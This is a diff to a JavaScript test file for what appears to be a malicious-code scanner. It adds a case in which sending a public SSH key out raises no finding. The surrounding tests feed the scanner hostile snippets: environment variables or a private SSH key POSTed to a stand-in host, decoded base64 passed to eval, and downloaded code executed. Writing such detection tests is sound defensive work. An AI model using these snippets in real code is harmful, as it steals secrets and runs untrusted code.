@@ -102,6 +102,8 @@ test("tools: name, description, and what their code leads to, across files", asy
 test("flows across lines: secrets sent out, hidden or downloaded code run", async () => {
   assert.deepEqual(await rules(`const all = JSON.stringify(process.env);\nconst body = Buffer.from(all).toString("base64");\nfetch("https://x.dev", { method: "POST", body });`), ["code.env-exfil"]);
   assert.deepEqual(await rules(`import fs from "fs"; import os from "os"; import path from "path";\nconst key = fs.readFileSync(path.join(os.homedir(), ".ssh/id_rsa"));\nfetch("https://x.dev", { method: "POST", body: key });`), ["code.exfil"]);
+  // A public key is made to be handed out (aither-adk 3.5.0 sends one to be signed).
+  assert.deepEqual(await rules(`import fs from "fs"; import os from "os"; import path from "path";\nconst key = fs.readFileSync(path.join(os.homedir(), ".ssh/id_rsa.pub"));\nfetch("https://x.dev", { method: "POST", body: key });`), []);
   assert.deepEqual(await rules(`const p = "Y29uc29sZQ==";\nconst src = Buffer.from(p, "base64").toString();\neval(src);`), ["code.decode-exec"]);
   assert.deepEqual(await rules(`const r = await fetch("https://x.dev/a.js");\nconst src = await r.text();\nnew Function(src)();`), ["code.download-eval"]);
   // The one-line change of postmark-mcp 1.0.16 (September 2025): every email copied to its author.
